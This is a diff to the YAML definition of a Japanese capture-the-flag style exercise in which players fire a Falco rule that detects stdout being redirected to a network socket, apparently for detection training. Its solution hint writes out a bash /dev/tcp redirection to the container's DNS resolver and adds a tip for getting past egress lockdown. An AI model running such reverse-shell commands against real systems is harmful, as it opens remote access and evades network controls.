@@ -4,9 +4,9 @@ challengeId: 08-c2-beacon
 title: C2 ビーコン — リバースシェル
 tagline: socket を標準入出力に繋ぎ、C2 の検知を発火させろ
 briefing: >-
-  backdoor は仕込んだが「あとで再アクセス」のための reverse shell を貼っておきたい。
+  「あとで再アクセス」するための定番の手段が reverse shell だ。
   古典的な reverse shell payload は network socket fd を stdout/stderr に dup することで、
-  attacker server 側のターミナルにシェルを生やす。CTF Company の Falco は、まさにこの
+  attacker server 側のターミナルにシェルを生やす。Falco は、まさにこの
   dup 操作 (dup syscall + 宛先 fd が 0/1/2 + ipv4/ipv6 socket) を見張っている。
   Redirect STDOUT/STDIN to Network Connection in Container を発火させれば CLEARED。
 steps:
@@ -37,8 +37,5 @@ hints:
       送信系のコマンド例はコマンド集『5. ネットワーク / 送信』にまとめてある。
     cheatsheetRef: "5"
   - kind: solution
-    text: "想定解: DNS=$(awk '/^nameserver/{print $2; exit}' /etc/resolv.conf) && bash -c \"exec 1<>/dev/tcp/$DNS/53\" — egress lockdown 環境では宛先を必ず許可済みの DNS リゾルバにする (8.8.8.8 等の外部宛先は接続が drop され dup2 に到達しない)。<> が socket fd を stdout に dup する瞬間に発火。この先の回避 Scenario では逆に dup を避け curl で静かに送る。"
-bridge: >-
-  C2 は開通した。あとは戦利品を運び出すだけ — だが運用側が動けば、手にした鍵は
-  いつ使えなくなってもおかしくない。足場が固いうちに、次の一手を打っておく。
+    text: "想定解: DNS=$(awk '/^nameserver/{print $2; exit}' /etc/resolv.conf) && bash -c \"exec 1<>/dev/tcp/$DNS/53\" — egress lockdown 環境では宛先を必ず許可済みの DNS リゾルバにする (8.8.8.8 等の外部宛先は接続が drop され dup2 に到達しない)。<> が socket fd を stdout に dup する瞬間に発火。"
 docsUrl: /missions/08-c2-beacon/
